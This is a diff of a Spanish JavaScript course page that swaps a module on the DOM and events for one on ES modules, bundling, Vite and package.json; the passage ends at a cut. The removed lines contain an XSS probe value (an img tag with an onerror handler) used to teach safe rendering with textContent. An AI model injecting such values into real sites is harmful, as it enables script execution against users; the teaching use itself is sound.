@@ -1,8 +1,10 @@
-# Módulo 8: El DOM y eventos del navegador
+# Módulo 8: Módulos modernos y herramientas de build
+
+> **De dónde venimos:** En el [Módulo 7: Async/await](/curso/javascript/7) cerraste *Cliente que consume una API pública con reintentos, timeout y cancelación*. Ahora abres `~/labs/javascript/m8` dentro del proyecto **Seguimiento público accesible** para dar el siguiente paso lógico: **Módulos modernos y herramientas de build**.
 
 ## Aprende construyendo
 
-### Tema 1: Selección y manipulación del DOM · Intermedio · 45 min
+### Tema 1: ESM frente a CommonJS · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -11,132 +13,33 @@
 
 Al finalizar este tema podrás:
 
-- Seleccionar nodos del DOM con `querySelector`, validar su existencia y construir listas dinámicas usando `DocumentFragment` para agrupar inserciones.
-- Renderizar datos externos de forma segura con `textContent` en lugar de `innerHTML`, neutralizando payloads de inyección HTML/XSS.
-- Reemplazar el contenido de un contenedor en una sola operación con `replaceChildren()` sin duplicar elementos en re-renderizados.
+- Configurar un proyecto Node.js en modo ESM mediante `"type": "module"` en `package.json` y separar el dominio (`crearGuia`) de su punto de entrada.
+- Distinguir la resolución estática de `import`/`export` en ESM frente a la carga dinámica con `require` en CommonJS.
+- Diagnosticar errores típicos al ejecutar módulos ESM directamente en Node, como omitir la extensión `.js` o mezclar sintaxis CommonJS y ESM.
 
-> **Problema real:** Una lista de entregas construida concatenando cadenas en `innerHTML` ejecuta un ataque XSS cuando el número de guía contiene `<img src=x onerror=alert(1)>`, y además provoca múltiples recálculos de layout al insertar cada `<li>` uno por uno directamente en el documento vivo.
+> **Problema real:** Un servicio Node.js migrado parcialmente a `import`/`export` falla al arrancar con `ERR_MODULE_NOT_FOUND` porque las rutas relativas omiten `.js`, o lanza `ReferenceError: require is not defined in ES module scope` al mezclar archivos CommonJS sin extensión `.cjs`.
 
-> **Modelo mental:** El DOM es un árbol vivo conectado al motor de renderizado del navegador: cada mutación directa puede disparar cálculos de estilo y layout (*reflow*); construir los nodos dentro de un `DocumentFragment` desconectado y volcarlos de una sola vez con `replaceChildren()` reduce el trabajo del navegador, mientras que `textContent` asigna nodos de texto puros sin invocar al parser HTML.
-
-#### Glosario del tema
-
-- **DocumentFragment:** Contenedor ligero en memoria fuera del árbol activo del documento que permite ensamblar múltiples nodos antes de insertarlos en una única operación.
-- **`textContent`:** Propiedad que lee o escribe texto plano en un nodo sin interpretar etiquetas HTML, previniendo inyección de scripts.
-- **`replaceChildren()`:** Método del DOM que elimina los hijos existentes de un contenedor e inserta los nuevos nodos en una sola llamada atómica.
-
-</details>
-
-<details>
-<summary><strong>Capa 2 — Construcción</strong></summary>
-
-#### Implementación paso a paso
-```bash
-mkdir ejemplo-dom
-cd ejemplo-dom
-npm init -y
-npm install --save-dev vite
-npm pkg set type=module scripts.dev="vite"
-mkdir -p src/ui
-touch index.html
-```
-
-```html
-<!doctype html>
-<html lang="es">
-  <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Entregas</title>
-  </head>
-  <body>
-    <ul id="guias" aria-live="polite"></ul>
-    <script type="module" src="/src/main.js"></script>
-  </body>
-</html>
-```
-
-```js
-export function renderGuias(lista, guias) {
-  // El fragmento permanece fuera del documento hasta estar completo.
-  const fragmento = document.createDocumentFragment();
-
-  for (const guia of guias) {
-    const elemento = document.createElement("li");
-    elemento.dataset.numero = guia.numero;
-
-    const numero = document.createElement("strong");
-    // textContent trata cualquier valor externo como texto, no como HTML.
-    numero.textContent = guia.numero;
-    elemento.append(numero, ` — ${guia.estado}`);
-    fragmento.append(elemento);
-  }
-
-  // replaceChildren evita duplicar filas al volver a renderizar.
-  lista.replaceChildren(fragmento);
-}
-```
-
-```js
-import { renderGuias } from "./ui/render-guias.js";
-
-const guias = [
-  { numero: "RF-101", estado: "CREADA" },
-  { numero: "RF-102", estado: "EN_RUTA" },
-  { numero: "<img src=x onerror=alert(1)>", estado: "REVISAR" },
-];
-
-const lista = document.querySelector("#guias");
-if (!lista) throw new Error("No existe #guias en index.html");
-renderGuias(lista, guias);
-```
-
-```bash
-npm run dev
-```
-
-> **Trampa común:** Usar `innerHTML` para insertar datos que provienen de una API o de un usuario confiando en que "solo serán códigos alfanuméricos"; en cuanto llega un valor como `<img src=x onerror=alert(1)>`, el navegador parsea la etiqueta y ejecuta JavaScript arbitrario.
-
-#### Ejercicio verificable 1
-
-En el ejemplo de `src/main.js`, la tercera guía tiene `numero: "<img src=x onerror=alert(1)>"`. ¿Qué se muestra en pantalla al ejecutar `renderGuias(lista, guias)` y por qué no se dispara `alert(1)`?
-
-**Respuesta esperada:** Se muestra literalmente el texto `<img src=x onerror=alert(1)> — REVISAR` dentro del `<li>` y no se ejecuta ningún script, porque `numero.textContent = guia.numero` inserta caracteres literales sin pasar por el parser HTML del navegador.
-
-</details>
-
-### Tema 2: Delegación de eventos · Intermedio · 40 min
-
-<details open>
-<summary><strong>Capa 1 — Lectura</strong></summary>
-
-#### Objetivos
-
-Al finalizar este tema podrás:
-
-- Delegar clics de múltiples botones dinámicos a un único listener en el contenedor padre aprovechando el burbujeo (*event bubbling*).
-- Localizar con seguridad el botón accionado y su fila contenedora mediante `event.target.closest(...)` comprobando pertenencia con `lista.contains(boton)`.
-- Devolver una función de limpieza (`removeEventListener`) para evitar listeners huérfanos al desmontar la vista.
-
-> **Problema real:** Una tabla de entregas registra un `addEventListener("click")` individual en cada botón al renderizar; cuando se añaden nuevas filas con `insertAdjacentHTML` los nuevos botones no responden, y al re-renderizar la lista quedan decenas de listeners retenidos en memoria.
-
-> **Modelo mental:** Cuando el usuario hace clic en un elemento (o en un `<span>`/icono dentro de un botón), el evento nace en `event.target` y sube por sus ancestros hasta `document` (*bubbling*); un único listener en el `<ul>` intercepta todos los clics —incluso de filas creadas después— y usa `closest()` para encontrar el ancestro interactivo exacto.
+> **Modelo mental:** En ESM el motor V8 construye el grafo completo de módulos en tres fases antes de ejecutar código (construcción, instanciación de bindings vivos y evaluación); en CommonJS, `require()` se ejecuta de forma síncrona durante el tiempo de ejecución devolviendo una copia del objeto `module.exports`.
 
 #### Glosario del tema
 
-- **Event bubbling (burbujeo):** Fase de propagación en la que un evento DOM asciende desde el nodo origen (`event.target`) hacia sus ancestros hasta la raíz.
-- **Delegación de eventos:** Patrón que adjunta un solo listener a un contenedor padre estable para gestionar eventos de múltiples hijos presentes y futuros.
-- **`Element.closest(selector)`:** Método que recorre el propio elemento y sus ancestros hacia arriba devolviendo la primera coincidencia con el selector CSS o `null`.
+- **ESM (ECMAScript Modules):** Sistema estándar de módulos de JavaScript basado en `import`/`export` estáticos, analizable antes de la ejecución.
+- **CommonJS (CJS):** Formato histórico de Node.js basado en `require()` y `module.exports`, resuelto dinámicamente en tiempo de ejecución.
+- **Export nombrado:** Contrato explícito (`export function crearGuia`) que obliga al consumidor a importar el símbolo con su nombre exacto y facilita el análisis estático.
 
 #### CÓMO FUNCIONA
 ```mermaid
-flowchart BT
-    BUTTON["botón dentro de una guía"] --> LI["li[data-numero]"] --> LIST["ul: único listener"]
+flowchart LR
+    ESM["ESM: import/export estático"] --> GRAPH["grafo analizable"] --> SHAKE["tree-shaking"]
+    CJS["CommonJS: require dinámico"] --> RUNTIME["resolución al ejecutar"]
 ```
 
-1. **Burbujeo desde el elemento pulsado (*bubbling*):** Al hacer clic en un botón dentro de una fila de guía, el evento nace en ese botón (`event.target`) y asciende hacia `li[data-numero]` y luego hasta el `<ul>` padre.
-2. **Un único listener en el contenedor `<ul>`:** En vez de registrar cientos de `addEventListener` por cada botón, el listener en `<ul>` intercepta todos los clics y verifica con `event.target.closest('button')` si provienen de un botón válido y con `closest('li[data-numero]')` a qué guía pertenecen.
-3. **Menos memoria y soporte automático para filas dinámicas:** Cualquier fila nueva añadida después al `<ul>` funciona inmediatamente sin registrar listeners extra y sin acumular fugas al re-renderizar.
+1. **Grafo estático en ESM (`import`/`export`):** Al ser declarativos y evaluarse antes de ejecutar el código, las herramientas de build construyen el grafo completo de dependencias de forma estática y aplican *tree-shaking* eliminando exports no utilizados.
+2. **Resolución dinámica en CommonJS (`require`):** Como `require()` es una función síncrona que puede llamarse dentro de `if` o con rutas construidas en ejecución, el grafo solo se conoce al correr el programa y dificulta la poda automática.
+3. **Implicación práctica:** Usar ESM en proyectos nuevos estandariza el código entre Node.js y navegadores modernos y habilita optimizaciones de empaquetado más agresivas.
+
+#### REGLA PRÁCTICA
+Para código nuevo, usa ESM (`import`/`export`): al ser estático, una herramienta de build puede analizar el grafo de dependencias antes de ejecutar nada y eliminar lo que no se usa (tree-shaking). Solo recurre a `require` dinámico de CommonJS cuando necesites decidir en tiempo de ejecución qué módulo cargar, algo que ESM no permite de forma estática.
 
 </details>
 
@@ -144,62 +47,162 @@ flowchart BT
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `package.json` · Estado previo: arrancas limpio en `~/labs/javascript/m8` tras completar la preparación inicial del capítulo · Ejecución: `mkdir ejemplo-esm-cjs`.
+
+
 ```bash
-mkdir ejemplo-eventos-dom
-cd ejemplo-eventos-dom
+mkdir ejemplo-esm-cjs
+cd ejemplo-esm-cjs
 npm init -y
 mkdir src
-touch index.html
 ```
 
-```js
-export function delegarAcciones(lista, alSeleccionar) {
-  const manejarClick = (event) => {
-    // closest tolera que el clic ocurra en un icono dentro del botón.
-    const boton = event.target.closest("button[data-action]");
-    if (!boton || !lista.contains(boton)) return;
+```text
+academia-web/
+├── package.json
+└── src/
+    ├── dominio/
+    │   └── guia.js
+    └── main.js
+```
 
-    const fila = boton.closest("li[data-numero]");
-    if (!fila) return;
-
-    alSeleccionar({ accion: boton.dataset.action, numero: fila.dataset.numero });
-  };
-
-  lista.addEventListener("click", manejarClick);
-  // Devolver cleanup permite desmontar la vista sin dejar listeners vivos.
-  return () => lista.removeEventListener("click", manejarClick);
+```json
+{
+  "name": "academia-web",
+  "private": true,
+  "type": "module",
+  "scripts": { "start": "node src/main.js" }
 }
 ```
 
 ```js
-import { delegarAcciones } from "./ui/eventos-guias.js";
+// Export nombrado: el consumidor conoce el nombre del contrato.
+export const ESTADOS = Object.freeze({ CREADA: "CREADA" });
 
-const dejarDeEscuchar = delegarAcciones(lista, ({ accion, numero }) => {
-  console.log(`ACCIÓN ${accion} PARA ${numero}`);
-});
+export function crearGuia(numero) {
+  // El dominio construye un objeto válido; no imprime ni lee la terminal.
+  if (!numero?.trim()) throw new TypeError("numero es obligatorio");
+  return { numero, estado: ESTADOS.CREADA };
+}
+```
 
-// La fila añadida después queda cubierta por el listener del contenedor.
-lista.insertAdjacentHTML(
-  "beforeend",
-  '<li data-numero="RF-103"><button data-action="entregar">Entregar RF-103</button></li>',
-);
+```js
+// La ruta incluye la extensión porque este archivo se ejecuta directamente en Node.
+import { crearGuia } from "./dominio/guia.js";
+
+const guia = crearGuia("RF-101");
+console.log(guia);
+```
+
+> **Trampa común:** Importar `./dominio/guia` sin la extensión `.js` funciona en algunos bundlers pero falla en Node.js puro con `ERR_MODULE_NOT_FOUND`, porque el algoritmo de resolución ESM de Node exige rutas explícitas con extensión.
+
+#### Ejercicio verificable 1
+
+Si en `src/main.js` cambias `import { crearGuia } from "./dominio/guia.js"` por `const { crearGuia } = require("./dominio/guia.js")` manteniendo `"type": "module"` en `package.json`, ¿qué error lanza Node.js al ejecutar `npm start` y por qué?
+
+**Respuesta esperada:** Lanza `ReferenceError: require is not defined in ES module scope` porque `"type": "module"` le indica a Node que interprete todos los `.js` del paquete como ESM, donde `require` no existe como variable global del módulo.
+
+</details>
+
+### Tema 2: Tree-shaking y code-splitting · Intermedio · 40 min
+
+<details open>
+<summary><strong>Capa 1 — Lectura</strong></summary>
+
+#### Objetivos
+
+Al finalizar este tema podrás:
+
+- Diferenciar la eliminación de código muerto (*tree-shaking*) de la división en fragmentos bajo demanda (*code-splitting*) con `import()`.
+- Generar un bundle de producción con Vite/Rollup y verificar en los artefactos reales que `reporteNuncaUsado` desapareció y `auditoria.js` quedó en un chunk separado.
+- Medir el impacto de ambas técnicas en el tamaño del chunk inicial de la aplicación.
+
+> **Problema real:** Una aplicación web tarda varios segundos en volverse interactiva en conexiones móviles porque importa estáticamente módulos pesados de reportes y auditoría que el usuario solo abre en una pantalla secundaria, y además incluye utilidades nunca invocadas con efectos laterales ocultos que impiden al bundler descartarlas.
+
+> **Modelo mental:** Rollup recorre el árbol sintáctico (AST) desde el punto de entrada siguiendo únicamente los `import` estáticos que realmente se referencian para podar exports puros no usados (*tree-shaking*); cuando encuentra un `import()` dinámico, corta el grafo en ese borde y emite un chunk independiente que el navegador descarga solo cuando se ejecuta esa línea.
+
+#### Glosario del tema
+
+- **Tree-shaking:** Eliminación en tiempo de build de exports ESM no referenciados y libres de efectos laterales (*side effects*).
+- **Code-splitting:** Separación del bundle en múltiples chunks para que el navegador descargue únicamente el código necesario en la carga inicial.
+- **Efecto lateral (*side effect*):** Código que muta estado externo al evaluarse el módulo (como modificar `window` o registrar listeners globales), impidiendo que el bundler lo elimine de forma segura.
+
+#### CÓMO FUNCIONA
+```mermaid
+flowchart LR
+    SOURCE["módulos fuente"] --> SHAKE["eliminar exports no usados"] --> MAIN["chunk inicial"]
+    SOURCE --> SPLIT["import dinámico"] --> LAZY["chunk bajo demanda"]
+```
+
+1. **Poda de código muerto (*tree-shaking*):** El bundler analiza los `import`/`export` estáticos desde los módulos fuente y descarta las funciones puras no referenciadas antes de construir el `chunk inicial`.
+2. **División de carga (*code-splitting*):** Cada `import()` dinámico actúa como punto de corte explícito donde el bundler separa un `chunk bajo demanda` independiente del bundle principal.
+3. **Impacto en velocidad de arranque:** El navegador descarga únicamente el código mínimo para mostrar la pantalla inicial y pide los chunks secundarios solo cuando el usuario realmente abre esas vistas.
+
+</details>
+
+<details>
+<summary><strong>Capa 2 — Construcción</strong></summary>
+
+#### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `auditoria.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 1** dentro de `~/labs/javascript/m8` · Ejecución: `mkdir ejemplo-code-splitting`.
+
+
+```bash
+mkdir ejemplo-code-splitting
+cd ejemplo-code-splitting
+npm init -y
+mkdir src
 ```
 
 ```bash
-npm run dev
+npm install --save-dev vite
+npm pkg set scripts.dev="vite" scripts.build="vite build"
 ```
 
-> **Trampa común:** Comparar `event.target.matches("button[data-action]")` en lugar de usar `event.target.closest("button[data-action]")`; si el botón contiene un `<span>` o un icono SVG interno, el clic sobre el icono hace que `event.target` sea el icono y la acción se ignora silenciosamente.
+```js
+export function resumenDiario(entregas) {
+  // Este export sí se usa y debe permanecer en el chunk inicial.
+  return `Entregas del día: ${entregas.length}`;
+}
+
+export function reporteNuncaUsado() {
+  // Al no importarse y no tener efectos laterales, Rollup puede eliminarlo.
+  return "MARCADOR_ELIMINADO";
+}
+```
+
+```js
+export function abrirAuditoria() {
+  // Este texto permite localizar el módulo en el chunk diferido.
+  console.log("AUDITORIA_CARGADA");
+}
+```
+
+```js
+import { resumenDiario } from "./reportes.js";
+
+console.log(resumenDiario([{ numero: "RF-101" }]));
+
+document.querySelector("#auditoria").addEventListener("click", async () => {
+  // import() crea un límite de carga bajo demanda para el bundler.
+  const { abrirAuditoria } = await import("./auditoria.js");
+  abrirAuditoria();
+});
+```
+
+> **Trampa común:** Importar `auditoria.js` de forma estática en otro archivo del proyecto anula el *code-splitting*: Rollup detecta que el módulo ya es requerido al arranque y lo fusiona dentro del chunk inicial aunque mantengas el `import()` dinámico en el manejador del clic.
 
 #### Ejercicio verificable 2
 
-En `delegarAcciones`, ¿para qué sirve la comprobación `!lista.contains(boton)` después de `event.target.closest("button[data-action]")`?
+Tras ejecutar `npm run build` con el código del tema, buscas en la carpeta `dist/assets/` las cadenas `MARCADOR_ELIMINADO` y `AUDITORIA_CARGADA`. ¿En qué archivo debería aparecer cada una?
 
-**Respuesta esperada:** Garantiza que el botón encontrado esté realmente dentro de la lista que administra ese listener y no en un ancestro exterior (en caso de que `lista` estuviera anidada dentro de otro botón o componente con `data-action`).
+**Respuesta esperada:** `MARCADOR_ELIMINADO` no debe aparecer en ningún archivo porque `reporteNuncaUsado` no se importa y el *tree-shaking* lo elimina; `AUDITORIA_CARGADA` debe aparecer únicamente en un chunk separado del bundle principal, cargado al hacer clic en `#auditoria`.
 
 </details>
 
-### Tema 3: Formularios y validación nativa · Intermedio · 40 min
+### Tema 3: Vite y esbuild · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -208,19 +211,30 @@ En `delegarAcciones`, ¿para qué sirve la comprobación `!lista.contains(boton)
 
 Al finalizar este tema podrás:
 
-- Declarar restricciones de entrada con HTML nativo (`required`, `pattern`, `type="number"`, `min`, `step`) y asociar ayuda contextual con `aria-describedby`.
-- Personalizar los mensajes de error con la Constraint Validation API (`setCustomValidity`, `reportValidity`) sin bloquear permanentemente el campo.
-- Extraer valores tipados con `FormData` y justificar por qué la validación en cliente mejora la UX pero nunca sustituye la validación en el servidor.
+- Crear una aplicación web con Vite desde cero y ejecutar tanto el servidor de desarrollo (`npm run dev`) como el artefacto de producción (`npm run build` + `npm run preview`).
+- Explicar por qué Vite usa ESM nativo y `esbuild` en desarrollo, pero delega el empaquetado de producción a Rollup.
+- Diagnosticar errores de resolución de módulos o assets al servir la aplicación en desarrollo frente a la vista previa de producción.
 
-> **Problema real:** Un formulario define `setCustomValidity("Formato inválido")` al detectar un error, pero olvida limpiarlo en el evento `input`; aunque el usuario corrija el código a `RF-200`, el navegador sigue bloqueando el envío como si el campo continuara inválido.
+> **Problema real:** Un equipo nota que el servidor de desarrollo tarda 40 segundos en arrancar tras añadir nuevas pantallas porque el bundler reconstruye todo el grafo en cada inicio, y al pasar a producción aparecen rutas rotas a estilos o scripts que sí funcionaban en local.
 
-> **Modelo mental:** Cada control de formulario mantiene un estado interno `ValidityState` evaluado por el navegador; llamar a `setCustomValidity(mensaje)` marca `customError = true` hasta que se restablezca con cadena vacía `""`, y `new FormData(formulario)` captura en un mapa todos los controles con atributo `name` como strings (que deben convertirse explícitamente, como `Number(...)` para valores numéricos).
+> **Modelo mental:** En desarrollo, Vite sirve cada módulo ESM bajo demanda al navegador y usa `esbuild` (escrito en Go) solo para pre-empaquetar dependencias de `node_modules` y transpilar archivos individuales al vuelo; en producción, Rollup analiza el grafo entero para generar chunks minificados con hash de contenido en `dist/`.
 
 #### Glosario del tema
 
-- **Constraint Validation API:** Interfaz nativa del navegador (`reportValidity`, `setCustomValidity`, `ValidityState`) para validar formularios y mostrar mensajes accesibles.
-- **`FormData`:** Estructura que recopila los pares clave-valor de un `<form>` a partir del atributo `name` de cada control.
-- **Validación en doble frontera:** Principio de seguridad donde el cliente valida para dar retroalimentación inmediata y el servidor vuelve a validar porque el cliente siempre es manipulable.
+- **Vite:** Herramienta de frontend que combina un servidor de desarrollo basado en ESM nativo con un pipeline de build de producción sobre Rollup.
+- **esbuild:** Empaquetador y transpilador ultrarrápido escrito en Go que Vite emplea en desarrollo para pre-empaquetar dependencias y transformar sintaxis.
+- **Hash de contenido:** Sufijo derivado del contenido de un asset compilado (por ejemplo `index-4a9b2c.js`) que permite caché agresiva en CDN sin servir versiones obsoletas.
+
+#### CÓMO FUNCIONA
+```mermaid
+flowchart LR
+    DEV["npm run dev"] --> NATIVE["ESM nativo + transformaciones esbuild"]
+    BUILD["npm run build"] --> ROLLUP["Rollup"] --> DIST["dist: chunks, hash y minificación"]
+```
+
+1. **Desarrollo instantáneo (`npm run dev`):** Vite no empaqueta toda la app al arrancar; sirve los archivos como ESM nativo directamente al navegador bajo demanda y usa `esbuild` (en Go) para transpilar archivos individuales y pre-empaquetar `node_modules` en milisegundos.
+2. **Empaquetado optimizado para producción (`npm run build`):** Al compilar para producción, Vite delega en `Rollup` para analizar todo el grafo, aplicar *tree-shaking*, dividir chunks, minificar y añadir *hashes* de caché en `dist/`.
+3. **Por qué conviene probar siempre el build:** Como `dev` y `build` usan mecanismos distintos, verificar con `vite preview` detecta rutas rotas o imports inválidos antes de desplegar.
 
 </details>
 
@@ -228,61 +242,66 @@ Al finalizar este tema podrás:
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
-```html
-<form id="nueva-guia">
-  <label for="numero">Número de guía</label>
-  <input id="numero" name="numero" required pattern="RF-[0-9]+"
-         aria-describedby="ayuda-numero" />
-  <small id="ayuda-numero">Ejemplo: RF-200</small>
-  <label for="peso">Peso en kg</label>
-  <input id="peso" name="peso" type="number" min="0.1" step="0.1" required />
-  <button>Crear entrega</button>
-</form>
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `index-4a9b2c.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 2** dentro de `~/labs/javascript/m8` · Ejecución: `mkdir ejemplo-vite`.
+
+
+```bash
+mkdir ejemplo-vite
+cd ejemplo-vite
+npm init -y
+npm install -D vite
+mkdir src
 ```
 
 ```bash
-mkdir ejemplo-formularios
-cd ejemplo-formularios
-npm init -y
-mkdir src
-touch index.html
+npm create vite@latest academia-web -- --template vanilla
+cd academia-web
+npm install
 ```
 
 ```js
-export function prepararFormulario(formulario, alCrear) {
-  const numero = formulario.elements.namedItem("numero");
+import "./style.css";
 
-  numero.addEventListener("invalid", () => {
-    // El mensaje ofrece formato y ejemplo, no solamente dice “inválido”.
-    numero.setCustomValidity("Usa RF- seguido de números, por ejemplo RF-200");
-  });
-  numero.addEventListener("input", () => numero.setCustomValidity(""));
+const entregas = [
+  { numero: "RF-101", estado: "CREADA" },
+  { numero: "RF-102", estado: "EN_RUTA" },
+];
 
-  formulario.addEventListener("submit", (event) => {
-    event.preventDefault();
-    if (!formulario.reportValidity()) return;
-    const datos = new FormData(formulario);
-    alCrear({ numero: datos.get("numero"), pesoKg: Number(datos.get("peso")) });
-    formulario.reset();
-  });
-}
+// map transforma datos del dominio en elementos visuales independientes.
+const elementos = entregas
+  .map(({ numero, estado }) => `<li><strong>${numero}</strong> — ${estado}</li>`)
+  .join("");
+
+document.querySelector("#app").innerHTML = `
+  <main>
+    <h1>Academia</h1>
+    <p>Entregas activas</p>
+    <ul>${elementos}</ul>
+  </main>
+`;
 ```
 
 ```bash
 npm run dev
 ```
 
-> **Trampa común:** Olvidar el atributo `name` en un `<input>` y luego intentar leerlo con `new FormData(formulario).get("peso")`: `FormData` ignora cualquier campo sin `name` y devuelve `null`, provocando que `Number(null)` se convierta silenciosamente en `0`.
+```bash
+npm run build
+npm run preview
+```
+
+> **Trampa común:** Dar por válida la aplicación solo porque funciona con `npm run dev` sin probar `npm run build` y `npm run preview`; los errores de rutas públicas, imports dinámicos no analizables o variables de entorno solo suelen aflorar en el bundle generado por Rollup.
 
 #### Ejercicio verificable 3
 
-¿Qué ocurre si eliminas la línea `numero.addEventListener("input", () => numero.setCustomValidity(""));` en `prepararFormulario` y el usuario envía primero un código vacío y luego escribe `RF-200`?
+¿Por qué `npm run dev` arranca casi al instante incluso cuando el proyecto crece en número de módulos, mientras que `npm run build` tarda proporcionalmente al tamaño total del código?
 
-**Respuesta esperada:** El formulario nunca permitirá el envío aunque `RF-200` cumpla `pattern="RF-[0-9]+"`, porque el mensaje personalizado asignado en el evento `invalid` mantiene el campo marcado como inválido hasta que se limpie explícitamente con `setCustomValidity("")`.
+**Respuesta esperada:** Porque en desarrollo Vite no empaqueta toda la aplicación antes de arrancar: sirve los archivos ESM al navegador solo cuando una ruta los solicita; en `npm run build`, Rollup debe recorrer, optimizar, minificar y dividir todo el grafo para producir `dist/`.
 
 </details>
 
-### Tema 4: Formularios accesibles: validar, anunciar y conservar la entrada · Intermedio · 40 min
+### Tema 4: package.json — exports, type y scripts · Intermedio · 40 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -291,19 +310,31 @@ npm run dev
 
 Al finalizar este tema podrás:
 
-- Implementar validación personalizada con `novalidate` y `event.preventDefault()` que conserve intacto el texto escrito por el usuario cuando ocurre un error.
-- Comunicar estados de validación a tecnologías de asistencia mediante `aria-invalid`, `aria-describedby` y una región viva `role="status"`.
-- Devolver el foco al campo erróneo (`input.focus()`) para que la corrección con teclado sea inmediata.
+- Configurar `"type"`, `"scripts"` y `"exports"` en `package.json` con un contrato claro entre el paquete y sus consumidores.
+- Encapsular rutas internas de una librería mediante el mapa `"exports"` para exponer únicamente los puntos de entrada públicos.
+- Ejecutar verificaciones reproducibles con `npm run check` y diagnosticar errores de JSON inválido o subrutas no exportadas.
 
-> **Problema real:** Al enviar un formulario con un código mal escrito, la página se recarga o limpia el campo borrando lo que el usuario tecleó, y el mensaje de error aparece solo en color rojo sin anunciarse a lectores de pantalla ni mover el foco al control que requiere corrección.
+> **Problema real:** Un consumidor importa directamente un archivo interno (`@academia/dominio/src/interno.js`) que el equipo de mantenimiento refactoriza semanas después, rompiendo la compilación de varios proyectos porque el paquete nunca restringió su API pública en `package.json`.
 
-> **Modelo mental:** Desactivar los globos nativos con `novalidate` transfiere al código la responsabilidad completa de accesibilidad: `preventDefault()` conserva el estado del DOM y del input, `aria-invalid="true"` marca semánticamente el error en el árbol de accesibilidad, `role="status"` anuncia cambios de `textContent` sin interrumpir abruptamente al usuario y `focus()` sitúa el cursor donde debe corregirse.
+> **Modelo mental:** `package.json` actúa como manifiesto de resolución para Node.js y los bundlers: `"type"` fija el modo de parseo de los `.js`, `"exports"` crea una frontera estricta que bloquea cualquier subruta no declarada con `ERR_PACKAGE_PATH_NOT_EXPORTED`, y `"scripts"` estandariza los comandos que ejecutan desarrolladores y CI.
 
 #### Glosario del tema
 
-- **`role="status"`:** Región viva implícita (`aria-live="polite"`) que hace que los lectores de pantalla anuncien actualizaciones de texto cuando terminan de hablar.
-- **`aria-invalid`:** Atributo ARIA que indica a las tecnologías de asistencia que el valor actual de un campo no supera la validación.
-- **`novalidate`:** Atributo de `<form>` que desactiva las burbujas de validación nativas del navegador para controlar la presentación y el anuncio de errores con JavaScript.
+- **Mapa `exports`:** Campo de `package.json` que define explícitamente qué subrutas puede importar un consumidor externo y oculta los archivos internos del paquete.
+- **`"type": "module"`:** Declaración del manifiesto que hace que Node.js interprete todos los archivos `.js` del alcance del paquete como ESM.
+- **Contrato de scripts:** Conjunto de comandos declarados en `"scripts"` (`dev`, `build`, `preview`, `check`) que garantizan la misma forma de construir y validar el proyecto en cualquier máquina.
+
+#### CÓMO FUNCIONA
+```mermaid
+flowchart LR
+    TYPE["type: formato de módulos"] --> NODE["interpretación de .js"]
+    EXPORTS["exports: API pública"] --> CONSUMER["consumidores permitidos"]
+    SCRIPTS["scripts: tareas repetibles"] --> TEAM["equipo y CI"]
+```
+
+1. **Formato de módulos con `"type"`:** Declarar `"type": "module"` indica a Node.js que interprete todos los archivos `.js` del paquete como ES Modules en vez de CommonJS.
+2. **Frontera pública estricta con `"exports"`:** El campo `exports` define los únicos puntos de entrada permitidos; cualquier consumidor que intente importar un archivo interno no listado recibe `ERR_PACKAGE_PATH_NOT_EXPORTED`, protegiendo tus refactors internos.
+3. **Automatización reproducible con `"scripts"`:** Centralizar `dev`, `build` y `test` en `scripts` garantiza que todo el equipo y los runners de CI ejecuten exactamente los mismos comandos.
 
 </details>
 
@@ -311,162 +342,140 @@ Al finalizar este tema podrás:
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `package.json` · Estado previo: continúas sobre el trabajo verificado en el **Tema 3** dentro de `~/labs/javascript/m8` · Ejecución: `mkdir ejemplo-package-exports`.
+
 ```bash
-mkdir formulario-accesible
-cd formulario-accesible
+mkdir ejemplo-package-exports
+cd ejemplo-package-exports
+npm init -y
+mkdir src
 ```
 
-```html
-<!doctype html>
-<html lang="es">
-<meta charset="utf-8">
-<title>Validar código</title>
-<form id="consulta" novalidate>
-  <label for="codigo">Código de envío</label>
-  <input id="codigo" aria-describedby="ayuda estado" required>
-  <p id="ayuda">Usa ENV- seguido de dígitos, por ejemplo ENV-42.</p>
-  <button>Comprobar formato</button>
-  <p id="estado" role="status"></p>
-</form>
-<script type="module" src="formulario.js"></script>
-</html>
+```json
+{
+  "name": "academia-web",
+  "private": true,
+  "type": "module",
+  "scripts": {
+    "dev": "vite",
+    "build": "vite build",
+    "preview": "vite preview",
+    "check": "npm run build"
+  },
+  "devDependencies": { "vite": "^7.0.0" }
+}
 ```
 
-```javascript
-const form = document.querySelector('#consulta');
-const input = document.querySelector('#codigo');
-const status = document.querySelector('#estado');
-form.addEventListener('submit', event => {
-  event.preventDefault(); // Conserva la página y el texto recibido.
-  const code = input.value.trim();
-  const valid = /^ENV-\d+$/.test(code);
-  input.setAttribute('aria-invalid', String(!valid));
-  status.textContent = valid
-    ? `Formato válido: ${code}. Aún no se consultó una entrega.`
-    : 'Corrige el código: debe empezar por ENV- y terminar en dígitos.';
-  if (!valid) input.focus();
+```json
+{
+  "name": "@academia/dominio",
+  "type": "module",
+  "exports": {
+    ".": "./src/index.js",
+    "./estados": "./src/estados.js"
+  }
+}
+```
+
+```bash
+npm run check
+```
+
